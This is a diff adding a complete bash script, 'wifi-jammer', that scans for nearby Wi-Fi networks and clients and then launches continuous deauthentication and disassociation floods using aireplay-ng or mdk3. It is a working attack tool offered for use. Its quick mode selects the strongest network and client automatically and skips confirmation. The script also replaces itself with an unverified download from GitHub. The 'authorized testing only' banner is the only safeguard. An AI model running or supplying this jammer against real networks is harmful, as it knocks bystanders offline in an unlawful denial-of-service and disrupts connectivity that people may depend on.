@@ -1,0 +1,702 @@
+#!/bin/bash
+
+_version_=1.3
+
+BASE_DIR="/usr/local/bin"
+
+# Colors
+RED='\033[1;31m'
+GREEN='\033[1;32m'
+CYAN='\033[0;36m'
+YELLOW='\033[1;33m'
+BLUE='\033[1;34m'
+MAGENTA='\033[1;35m'
+RESET='\033[0m'
+
+skip_update=false
+quick_mode=false
+case "$1" in
+  --help|-h)
+    echo -e "${CYAN}Usage: ${WHITE}wifi-jammer [options]${RESET}"
+    echo -e "\n${CYAN}Options:${RESET}"
+    echo -e "  ${GREEN}--help, -h${RESET}      Show this help message and exit"
+    echo -e "  ${GREEN}--force${RESET}         Skip update check and run tool directly"
+    echo -e "  ${GREEN}--quick${RESET}         Quick mode: auto-select defaults, skip confirmations"
+    echo -e "\n${CYAN}Examples:${RESET}"
+    echo -e "  ${WHITE}sudo wifi-jammer${RESET}           # Interactive mode"
+    echo -e "  ${WHITE}sudo wifi-jammer --quick${RESET}    # Quick mode with auto-selection"
+    echo -e "  ${WHITE}sudo wifi-jammer --force${RESET}    # Skip update check"
+    exit 0
+    ;;
+  --force)
+    skip_update=true
+    ;;
+  --quick)
+    quick_mode=true
+    ;;
+esac
+
+# Root check
+if [[ $EUID -ne 0 ]]; then
+  echo -e "${RED}Run as root!${RESET}"
+  exit 1
+fi
+
+# Cleanup function
+cleanup() {
+  echo -e "\n${YELLOW}🛑 Exiting and disabling monitor mode...${RESET}"
+
+  # Kill scanning terminal if running
+  if [[ -n "$scan_term_pid" ]]; then
+    kill "$scan_term_pid" 2>/dev/null
+    wait "$scan_term_pid" 2>/dev/null
+  fi
+
+  # Stop monitor mode
+  if [[ -n "$mon_interface" ]]; then
+    if iw dev "$mon_interface" &>/dev/null; then
+      echo -e "${CYAN}[*] Disabling monitor mode on $mon_interface...${RESET}"
+      airmon-ng stop "$mon_interface" > /dev/null 2>&1
+      # Give it a moment to settle
+      sleep 1
+    else
+      echo -e "${YELLOW}[!] Monitor interface $mon_interface no longer exists${RESET}"
+    fi
+  fi
+
+  # Clean up temporary files
+  rm -f /tmp/scan-01.csv /tmp/bssid_map.txt /tmp/clientscan-01.csv /tmp/clientlist.txt
+
+  # Restart NetworkManager
+  echo -e "${CYAN}[*] Restarting NetworkManager...${RESET}"
+  systemctl restart NetworkManager 2>/dev/null
+
+  # Restore cursor
+  tput cnorm
+  exit 0
+}
+
+trap cleanup EXIT
+
+# Function to check for latest version from GitHub
+check_update() {
+    echo -ne "\n${GREEN}[+]${CYAN} Checking for update: ${RESET}"
+
+    release_url='https://api.github.com/repos/LxaNce-Hacker/wifi-jammer/releases/latest'
+    new_version=$(curl -s "$release_url" | grep '"tag_name":' | awk -F\" '{print $4}')
+    tarball_url="https://github.com/LxaNce-Hacker/wifi-jammer/archive/refs/tags/${new_version}.tar.gz"
+
+    if [[ "$new_version" != "$_version_" ]]; then
+        echo -e "${ORANGE}Update found → $new_version${RESET}"
+        sleep 1
+        echo -e "${CYAN}[+] Downloading update...${RESET}"
+
+        TMP_DIR=$(mktemp -d)
+        curl -sL --fail "$tarball_url" -o "$TMP_DIR/wifi-jammer.tar.gz"
+
+        if [[ -f "$TMP_DIR/wifi-jammer.tar.gz" ]]; then
+            tar -xf "$TMP_DIR/wifi-jammer.tar.gz" -C "$TMP_DIR" --strip-components=1
+
+            if [[ -f "$TMP_DIR/wifi-jammer" ]]; then
+                chmod +x "$TMP_DIR/wifi-jammer"
+                install -m 755 "$TMP_DIR/wifi-jammer" /usr/local/bin/wifi-jammer
+                echo -e "${GREEN}[✓] Updated successfully to v$new_version! Relaunching...${RESET}"
+                rm -rf "$TMP_DIR"
+
+                # Relaunch the updated tool
+                exec /usr/local/bin/wifi-jammer "$@"
+            else
+                echo -e "${RED}[!] Extraction failed.${RESET}"
+                rm -rf "$TMP_DIR"
+                exit 1
+            fi
+        else
+            echo -e "${RED}[!] Failed to download update.${RESET}"
+            exit 1
+        fi
+    else
+        echo -e "${GREEN}Up to date (v$_version_)${RESET}"
+    fi
+}
+
+
+
+
+# Configuration constants
+QUICK_SCAN_DURATION=8
+INTERACTIVE_SCAN_DURATION=12
+
+# Detect interface
+interfaces=($(iw dev | awk '$1=="Interface"{print $2}'))
+interface=""
+mon_interface=""
+
+# Interface selection
+select_interface() {
+  if [[ ${#interfaces[@]} -eq 0 ]]; then
+    echo -e "${RED}No wireless interfaces found!${RESET}"
+    exit 1
+  elif [[ ${#interfaces[@]} -eq 1 ]]; then
+    interface="${interfaces[0]}"
+    echo -e "${CYAN}[*] Detected wireless interface: $interface${RESET}"
+  else
+    echo -e "\n📶 Available wireless interfaces:"
+    for i in "${!interfaces[@]}"; do
+      echo -e "$((i+1))) ${interfaces[i]}"
+    done
+
+    if [[ "$quick_mode" == true ]]; then
+      interface="${interfaces[0]}"
+      echo -e "${CYAN}Quick mode: Using first interface: $interface${RESET}"
+    else
+      echo -ne "\nSelect interface number (1-${#interfaces[@]}) [1]: "
+      read iface_num
+
+      # Default to 1 if empty
+      if [[ -z "$iface_num" ]]; then
+        iface_num=1
+      fi
+
+      if [[ "$iface_num" =~ ^[0-9]+$ ]] && [[ "$iface_num" -ge 1 ]] && [[ "$iface_num" -le ${#interfaces[@]} ]]; then
+        interface="${interfaces[$((iface_num-1))]}"
+        echo -e "${CYAN}[*] Selected interface: $interface${RESET}"
+      else
+        echo -e "${YELLOW}Invalid selection. Using first interface: ${interfaces[0]}${RESET}"
+        interface="${interfaces[0]}"
+      fi
+    fi
+  fi
+}
+scan_term_pid=""
+
+# Check required tools
+check_tools() {
+  local tools=("airmon-ng" "airodump-ng" "aireplay-ng" "iwconfig" "iw" "mdk3")
+  for tool in "${tools[@]}"; do
+    if ! command -v "$tool" >/dev/null 2>&1; then
+      if [[ "$tool" == "mdk3" ]]; then
+        echo -e "${YELLOW}Warning: mdk3 not found. Some advanced attacks won't be available.${RESET}"
+      else
+        echo -e "${RED}Error: $tool not found. Please install aircrack-ng suite.${RESET}"
+        exit 1
+      fi
+    fi
+  done
+}
+
+# Enable monitor mode
+enable_monitor() {
+  select_interface
+
+  if [[ -z "$interface" ]]; then
+    echo -e "${RED}No wireless interface found!${RESET}"
+    exit 1
+  fi
+
+  # Re-validate interface still exists
+  if ! iw dev | grep -q "Interface $interface"; then
+    echo -e "${RED}Selected interface $interface is no longer available!${RESET}"
+    exit 1
+  fi
+
+  if iwconfig "$interface" 2>/dev/null | grep -q "Mode:Monitor"; then
+    mon_interface="$interface"
+    echo -e "${GREEN}[✓] Already in monitor mode: $mon_interface${RESET}"
+  else
+    echo -e "${CYAN}[*] Stopping conflicting processes...${RESET}"
+    # Kill conflicting processes
+    airmon-ng check kill > /dev/null 2>&1
+
+    # Give processes a moment to terminate
+    sleep 1
+
+    echo -e "${CYAN}[*] Enabling monitor mode...${RESET}"
+    # Start monitor mode
+    monitor_output=$(airmon-ng start "$interface" 2>&1)
+
+    # Extract monitor interface name more reliably
+    if echo "$monitor_output" | grep -q "monitor mode enabled on"; then
+      # Extract interface name from line like: monitor mode enabled on [wlan0mon]
+      mon_interface=$(echo "$monitor_output" | grep "monitor mode enabled on" | sed 's/.*\[\([^]]*\)\].*/\1/')
+    elif echo "$monitor_output" | grep -q "monitor mode enabled"; then
+      # Fallback to previous method
+      mon_interface=$(echo "$monitor_output" | grep "monitor mode enabled" | awk '{print $NF}' | tr -d '[]')
+    else
+      # Final fallback: assume standard naming convention
+      mon_interface="${interface}mon"
+    fi
+
+    # Verify monitor mode is working with multiple checks
+    if iwconfig "$mon_interface" 2>/dev/null | grep -q "Mode:Monitor"; then
+      echo -e "${GREEN}[✓] Monitor enabled: $mon_interface${RESET}"
+    elif iw dev "$mon_interface" 2>/dev/null | grep -q "type monitor"; then
+      echo -e "${GREEN}[✓] Monitor enabled: $mon_interface${RESET}"
+    else
+      echo -e "${RED}Failed to enable monitor mode!${RESET}"
+      echo -e "${YELLOW}Monitor output: $monitor_output${RESET}"
+      exit 1
+    fi
+  fi
+
+  # Set maximum transmission power
+  echo -e "${CYAN}[*] Setting maximum TX Power...${RESET}"
+  iwconfig "$mon_interface" txpower 30 2>/dev/null || iwconfig "$mon_interface" txpower 20 2>/dev/null
+}
+
+# Scan networks in background
+scan_networks() {
+  if [[ "$quick_mode" == true ]]; then
+    band_filter="bg"
+    band_name="2.4 GHz"
+    echo -e "\n🌐 ${CYAN}Quick mode: Scanning 2.4 GHz band${RESET}"
+  else
+    echo -e "\n🌐 Select Wi-Fi Band to Scan:"
+    echo -e "1) 2.4 GHz ${GREEN}(recommended)${RESET}"
+    echo -e "2) 5 GHz"
+    read -p "Choice (1 or 2) [1]: " band_choice
+
+    # Default to 1 if empty or invalid
+    if [[ -z "$band_choice" ]]; then
+      band_choice="1"
+    fi
+
+    if [[ "$band_choice" == "1" ]]; then
+      band_filter="bg"
+      band_name="2.4 GHz"
+    elif [[ "$band_choice" == "2" ]]; then
+      band_filter="a"
+      band_name="5 GHz"
+    else
+      echo -e "${YELLOW}Invalid choice. Defaulting to 2.4 GHz${RESET}"
+      band_filter="bg"
+      band_name="2.4 GHz"
+    fi
+  fi
+
+  echo -e "[*] Opening airodump-ng for ${CYAN}${band_name}${RESET} band..."
+
+  # Remove old scan files
+  rm -f /tmp/scan-01.csv /tmp/scan-01.cap /tmp/scan-01.kismet.csv /tmp/scan-01.kismet.netxml
+
+  # Start scanning in background with proper command formatting
+  if command -v xterm >/dev/null 2>&1; then
+    xterm -title "WiFi Scanner - ${band_name}" -e "airodump-ng --band ${band_filter} --write /tmp/scan --output-format csv ${mon_interface}" &
+    scan_term_pid=$!
+  else
+    # Fallback to gnome-terminal if xterm not available
+    if command -v gnome-terminal >/dev/null 2>&1; then
+      gnome-terminal --title="WiFi Scanner - ${band_name}" -- bash -c "airodump-ng --band ${band_filter} --write /tmp/scan --output-format csv ${mon_interface}" &
+      scan_term_pid=$!
+    else
+      echo -e "${RED}No terminal emulator (xterm/gnome-terminal) found!${RESET}"
+      exit 1
+    fi
+  fi
+
+  # Progress indicator and configurable scan time
+  if [[ "$quick_mode" == true ]]; then
+    scan_duration=$QUICK_SCAN_DURATION
+    echo -e "\n${YELLOW}▶ Quick scan: Collecting networks for ${scan_duration} seconds...${RESET}"
+  else
+    scan_duration=$INTERACTIVE_SCAN_DURATION
+    echo -e "\n${YELLOW}▶ Scanning for networks... Press Enter to stop early, or wait ${scan_duration} seconds.${RESET}"
+  fi
+
+  # Progress indicator
+  for i in $(seq 1 $scan_duration); do
+    echo -ne "\r${CYAN}[*] Scanning... ${i}/${scan_duration}s${RESET}"
+    sleep 1
+  done
+  echo -e "\r${GREEN}[✓] Scan complete!${RESET}           "
+
+  # Stop the scan process
+  if [[ -n "$scan_term_pid" ]]; then
+    kill "$scan_term_pid" 2>/dev/null
+    wait "$scan_term_pid" 2>/dev/null
+  fi
+
+  # Give a moment for the scan to write data
+  sleep 1
+
+  # Restore cursor
+  tput cnorm
+}
+
+# List APs with security info
+list_aps() {
+  if [[ ! -f "/tmp/scan-01.csv" ]]; then
+    echo -e "${RED}Scan file not found! Make sure the scan ran properly.${RESET}"
+    exit 1
+  fi
+
+  echo -e "\n📡 Available Networks:\n"
+
+  # Enhanced AP listing with security information
+  awk -F, '
+    BEGIN {
+      i=1
+      print "Index|BSSID|Signal|Channel|Security|ESSID" > "/tmp/bssid_map.txt"
+    }
+    /^BSSID/ {
+      header_found=1
+      next
+    }
+    /^Station/ {
+      header_found=0
+    }
+    header_found && $1 ~ /^([0-9A-Fa-f]{2}:){5}[0-9A-Fa-f]{2}$/ {
+      bssid = $1
+      signal = $9
+      channel = $4
+      privacy = $6
+      cipher = $7
+      auth = $8
+      essid = ""
+
+      # Extract ESSID (everything from field 14 onwards)
+      for (j=14; j<=NF; j++) {
+        if (j > 14) essid = essid " "
+        essid = essid $j
+      }
+
+      # Clean up ESSID
+      gsub(/^[ \t]+|[ \t]+$/, "", essid)
+      if (essid == "" || essid == " ") essid = "<Hidden>"
+
+      # Determine security type
+      security = "OPN"
+      if (privacy ~ /WPA3/) security = "WPA3"
+      else if (privacy ~ /WPA2/) security = "WPA2"
+      else if (privacy ~ /WPA/) security = "WPA"
+      else if (privacy ~ /WEP/) security = "WEP"
+
+      if (auth ~ /PSK/ && cipher ~ /CCMP/) security = security " [AES]"
+      else if (auth ~ /PSK/ && cipher ~ /TKIP/) security = security " [TKIP]"
+      if (privacy ~ /MGT/) security = security " [PMF]"
+
+      # Color coding based on security
+      if (security == "OPN") color_code = "91"  # Red
+      else if (security ~ /WEP/) color_code = "93" # Yellow
+      else if (security ~ /WPA[^23]/) color_code = "94" # Blue
+      else if (security ~ /WPA2/) color_code = "92" # Green
+      else if (security ~ /WPA3/) color_code = "96" # Cyan
+      else color_code = "97" # White
+
+      # Print formatted output with colors
+      printf "[%d] \033[%sm%s\033[0m | %s dBm | CH %s | %s\n", i, color_code, bssid, signal, channel, essid
+
+      # Store mapping
+      printf "%d|%s|%s|%s|%s|%s\n", i, bssid, signal, channel, security, essid >> "/tmp/bssid_map.txt"
+      i++
+    }
+  ' /tmp/scan-01.csv
+
+  # Check if any networks were found
+  if [[ ! -s "/tmp/bssid_map.txt" ]] || [[ $(wc -l < "/tmp/bssid_map.txt") -le 1 ]]; then
+    echo -e "${RED}No networks found! Make sure the scan is running and try again.${RESET}"
+    exit 1
+  fi
+}
+
+# Select Target with security analysis
+select_target() {
+  local max_num=$(( $(wc -l < "/tmp/bssid_map.txt") - 1 ))
+
+  if [[ $max_num -le 0 ]]; then
+    echo -e "${RED}No valid targets available!${RESET}"
+    exit 1
+  fi
+
+  # Auto-select if only one network or in quick mode
+  if [[ $max_num -eq 1 ]] || [[ "$quick_mode" == true ]]; then
+    if [[ "$quick_mode" == true ]]; then
+      # In quick mode, select the strongest signal (remove ' dBm' and sort numerically)
+      num=$(tail -n +2 /tmp/bssid_map.txt | sed 's/ dBm//' | sort -t'|' -k3 -n | tail -1 | cut -d'|' -f1)
+      echo -e "\n🎯 ${CYAN}Quick mode: Auto-selecting strongest signal network${RESET}"
+    else
+      num=1
+      echo -e "\n🎯 ${CYAN}Only one network found, auto-selecting${RESET}"
+    fi
+  else
+    echo -ne "\nSelect target number (1-${max_num}): "
+    read num
+
+    # Validate input
+    if ! [[ "$num" =~ ^[0-9]+$ ]] || [[ "$num" -lt 1 ]] || [[ "$num" -gt "$max_num" ]]; then
+      echo -e "${RED}❌ Invalid selection. Please enter a number between 1 and ${max_num}.${RESET}"
+      exit 1
+    fi
+  fi
+
+  # Get target info from mapping file
+  target_line=$(sed -n "$((num + 1))p" /tmp/bssid_map.txt)
+  bssid=$(echo "$target_line" | cut -d'|' -f2)
+  channel=$(echo "$target_line" | cut -d'|' -f4)
+  security=$(echo "$target_line" | cut -d'|' -f5)
+  essid=$(echo "$target_line" | cut -d'|' -f6)
+
+  if [[ -z "$bssid" || -z "$channel" ]]; then
+    echo -e "${RED}❌ Invalid selection or corrupted data.${RESET}"
+    exit 1
+  fi
+
+  echo -e "[*] Target selected: ${CYAN}$essid${RESET} (${CYAN}$bssid${RESET}) on channel ${CYAN}$channel${RESET}"
+  echo -e "[*] Security: ${YELLOW}$security${RESET}"
+
+  # Warn about protected management frames
+  if [[ "$security" =~ "PMF" ]]; then
+    echo -e "${YELLOW}⚠ Warning: Target uses Protected Management Frames (PMF). Deauth attacks may be less effective.${RESET}"
+  fi
+}
+
+# Enhanced client scanning
+show_clients() {
+  echo -e "\n🔍 Scanning for connected clients on ${CYAN}$essid${RESET}..."
+
+  if [[ "$quick_mode" == true ]]; then
+    echo -e "${CYAN}Quick mode: Scanning for 6 seconds...${RESET}"
+  else
+    echo -e "${YELLOW}Scanning for clients... This will take about 6-8 seconds.${RESET}"
+  fi
+
+  # Remove old client scan files
+  rm -f /tmp/clientscan-01.csv /tmp/clientscan-01.cap /tmp/clientscan-01.kismet.csv /tmp/clientscan-01.kismet.netxml
+
+  # Clean channel value and set it
+  channel=$(echo "$channel" | tr -d ' ')
+  echo -e "${CYAN}[*] Setting channel to $channel...${RESET}"
+  iwconfig "$mon_interface" channel "$channel"
+  sleep 1
+
+  # Verify channel is set
+  current_freq=$(iwconfig "$mon_interface" 2>/dev/null | grep "Frequency" | awk '{print $2}')
+  echo -e "${GREEN}[✓] Channel set. Current frequency: $current_freq${RESET}"
+
+  # Start client scanning with proper command formatting
+  if command -v xterm >/dev/null 2>&1; then
+    xterm -title "Client Scanner - $essid" -hold -e "airodump-ng --bssid $bssid --channel $channel --write /tmp/clientscan --output-format csv $mon_interface" &
+    local client_scan_pid=$!
+    wait $client_scan_pid 2>/dev/null
+  else
+    if command -v gnome-terminal >/dev/null 2>&1; then
+      gnome-terminal --title="Client Scanner - $essid" --wait -- bash -c "airodump-ng --bssid $bssid --channel $channel --write /tmp/clientscan --output-format csv $mon_interface"
+    else
+      echo -e "${YELLOW}Running client scan in current terminal. Press Ctrl+C to stop.${RESET}"
+      timeout 30 airodump-ng --bssid "$bssid" --channel "$channel" --write /tmp/clientscan --output-format csv "$mon_interface" || true
+    fi
+  fi
+
+  # Wait a moment for file to be written
+  sleep 1
+
+  # Process client data if file exists
+  if [[ -f "/tmp/clientscan-01.csv" ]]; then
+    echo -e "\n📱 Detected Clients:"
+
+    # Extract client MAC addresses with signal strength
+    awk -F, '
+      /^Station/ { station_section=1; next }
+      station_section && $1 ~ /^([0-9A-Fa-f]{2}:){5}[0-9A-Fa-f]{2}$/ && $1 != "" {
+        gsub(/^[ \t]+|[ \t]+$/, "", $1)
+        gsub(/^[ \t]+|[ \t]+$/, "", $4)
+        if ($1 != "") {
+          printf "%d) %s (Power: %s dBm)\n", ++i, $1, $4
+        }
+      }
+    ' /tmp/clientscan-01.csv > /tmp/clientlist.txt
+
+    if [[ -s "/tmp/clientlist.txt" ]]; then
+      client_count=$(wc -l < /tmp/clientlist.txt)
+
+      if [[ "$quick_mode" == true ]] || [[ $client_count -eq 1 ]]; then
+        if [[ "$quick_mode" == true ]]; then
+          # In quick mode, select the strongest signal client (remove 'dBm' and sort numerically)
+          client_mac=$(sed 's/dBm//' /tmp/clientlist.txt | sort -k4 -n | tail -1 | awk '{print $2}')
+          echo -e "\n📱 ${CYAN}Quick mode: Auto-selecting strongest signal client${RESET}"
+        else
+          # Only one client, auto-select
+          client_mac=$(head -1 /tmp/clientlist.txt | awk '{print $2}')
+          echo -e "\n📱 ${CYAN}Only one client found, auto-selecting${RESET}"
+        fi
+        echo -e "[*] Selected client: ${CYAN}$client_mac${RESET}"
+      else
+        cat /tmp/clientlist.txt
+        echo ""
+        read -p "Select client number to target (or press Enter to target all clients): " client_num
+
+        if [[ -n "$client_num" ]] && [[ "$client_num" =~ ^[0-9]+$ ]]; then
+          client_mac=$(sed -n "${client_num}p" /tmp/clientlist.txt | awk '{print $2}')
+          if [[ -n "$client_mac" ]]; then
+            echo -e "[*] Selected client: ${CYAN}$client_mac${RESET}"
+          else
+            echo -e "${YELLOW}Invalid client selection. Will target all clients.${RESET}"
+            client_mac=""
+          fi
+        else
+          echo -e "[*] No specific client selected. Will target all clients."
+          client_mac=""
+        fi
+      fi
+    else
+      echo -e "${YELLOW}No clients detected. Attack will target the AP directly.${RESET}"
+      client_mac=""
+    fi
+  else
+    echo -e "${YELLOW}Client scan file not found. Attack will target the AP directly.${RESET}"
+    client_mac=""
+  fi
+}
+
+# Enhanced attack menu
+attack_menu() {
+  if [[ "$quick_mode" == true ]]; then
+    attack_type="standard"
+    echo -e "\n🎯 ${CYAN}Quick mode: Using standard deauth attack${RESET}"
+    echo -e "${YELLOW}⚠ Starting attack on $essid ($bssid)...${RESET}"
+  else
+    echo -e "\n🎯 Select Attack Method:"
+    echo -e "1) ${RED}Standard Deauth${RESET} - Continuous deauth frames ${GREEN}(recommended)${RESET}"
+    echo -e "2) ${MAGENTA}Mixed Attack${RESET} - Deauth + disassociation"
+    echo -e "3) ${BLUE}MDK3 Attack${RESET} - Advanced deauth with mdk3 𓆩😈𓆪 (if available)"
+    echo -e "4) ${CYAN}Coming Soon${RESET}..."
+
+    read -p "Choice (1-3) [1]: " attack_choice
+
+    # Default to 1 if empty
+    if [[ -z "$attack_choice" ]]; then
+      attack_choice="1"
+    fi
+
+    case $attack_choice in
+      1) attack_type="standard" ;;
+      2) attack_type="mixed" ;;
+      3) attack_type="mdk3" ;;
+      *)
+        echo -e "${YELLOW}Invalid choice. Using standard attack.${RESET}"
+        attack_type="standard"
+        ;;
+    esac
+
+    echo -ne "\n${YELLOW}⚠ Do you want to launch attack on $essid ($bssid)? (y/n) [y]: ${RESET}"
+    read confirm
+    # Default to yes if empty
+    if [[ -z "$confirm" ]]; then
+      confirm="y"
+    fi
+    if [[ "$confirm" != "y" && "$confirm" != "Y" ]]; then
+      echo -e "${CYAN}Aborting attack.${RESET}"
+      exit 0
+    fi
+  fi
+}
+
+# Enhanced deauth attack with multiple methods
+jam_attack() {
+  echo -e "\n[*] Setting channel to $channel..."
+  # Clean channel value and set it
+  clean_channel=$(echo "$channel" | tr -d ' ')
+  if iwconfig "$mon_interface" channel "$clean_channel" 2>/dev/null; then
+    sleep 2
+    # Verify channel is set correctly
+    current_channel=$(iwconfig "$mon_interface" 2>/dev/null | grep -o "Channel [0-9]*" | awk '{print $2}')
+    if [[ "$current_channel" == "$clean_channel" ]]; then
+      current_freq=$(iwconfig "$mon_interface" 2>/dev/null | grep "Frequency")
+      echo -e "${GREEN}[✓] Channel set. $current_freq${RESET}"
+    else
+      echo -e "${YELLOW}[!] Channel verification failed, but continuing...${RESET}"
+    fi
+  else
+    echo -e "${YELLOW}[!] Failed to set channel with iwconfig, trying alternative...${RESET}"
+    iw dev "$mon_interface" set channel "$clean_channel" 2>/dev/null || true
+  fi
+
+  echo -e "${RED}[⚔] Starting $attack_type attack... Press Ctrl+C to stop.${RESET}"
+  echo -e "${YELLOW}Target: $essid ($bssid) on channel $clean_channel${RESET}"
+
+  if [[ -n "$client_mac" ]]; then
+    echo -e "${YELLOW}Targeting specific client: $client_mac${RESET}"
+  else
+    echo -e "${YELLOW}Mode: Broadcast (targeting all clients)${RESET}"
+  fi
+
+  case $attack_type in
+    "standard")
+      if [[ -n "$client_mac" ]]; then
+        aireplay-ng --deauth 0 -a "$bssid" -c "$client_mac" "$mon_interface"
+      else
+        aireplay-ng --deauth 0 -a "$bssid" "$mon_interface"
+      fi
+      ;;
+
+    "mixed")
+      echo -e "${CYAN}[*] Using mixed deauth/disassoc attack${RESET}"
+      while true; do
+        if [[ -n "$client_mac" ]]; then
+          # Deauth attack
+          timeout 3 aireplay-ng --deauth 20 -a "$bssid" -c "$client_mac" "$mon_interface" &
+          # Disassociation attack
+          timeout 3 aireplay-ng --disassoc 20 -a "$bssid" -c "$client_mac" "$mon_interface" &
+        else
+          timeout 3 aireplay-ng --deauth 20 -a "$bssid" "$mon_interface" &
+          timeout 3 aireplay-ng --disassoc 20 -a "$bssid" "$mon_interface" &
+        fi
+        wait
+        sleep 1
+      done
+      ;;
+
+    "mdk3")
+      if command -v mdk3 >/dev/null 2>&1; then
+        echo -e "${CYAN}[*] Using MDK3 for advanced deauth${RESET}"
+        echo "$bssid" > /tmp/target_ap.txt
+        mdk3 "$mon_interface" d -b /tmp/target_ap.txt -c "$clean_channel"
+      else
+        echo -e "${RED}MDK3 not available. Falling back to standard attack.${RESET}"
+        if [[ -n "$client_mac" ]]; then
+          aireplay-ng --deauth 0 -a "$bssid" -c "$client_mac" "$mon_interface"
+        else
+          aireplay-ng --deauth 0 -a "$bssid" "$mon_interface"
+        fi
+      fi
+      ;;
+  esac
+}
+
+# Main execution flow
+main() {
+  clear
+
+  if [[ "$skip_update" != true ]]; then
+    check_update
+  else
+    echo -e "${YELLOW}[!] Skipping update check (forced run).${RESET}"
+  fi
+
+  echo -e "${CYAN}Enhanced WIFI-JAMMER v$_version_ ${RESET}"
+  echo -e "${YELLOW}For educational and authorized testing purposes only!${RESET}"
+
+  if [[ "$quick_mode" == true ]]; then
+    echo -e "${GREEN}🚀 Quick Mode: Auto-selecting defaults for faster operation${RESET}"
+  fi
+  echo ""
+
+  check_tools
+  enable_monitor
+  scan_networks
+  list_aps
+  select_target
+  show_clients
+  attack_menu
+  jam_attack
+}
+
+# Global variables
+bssid=""
+channel=""
+essid=""
+client_mac=""
+security=""
+attack_type=""
+
+# Run main function
+main $@
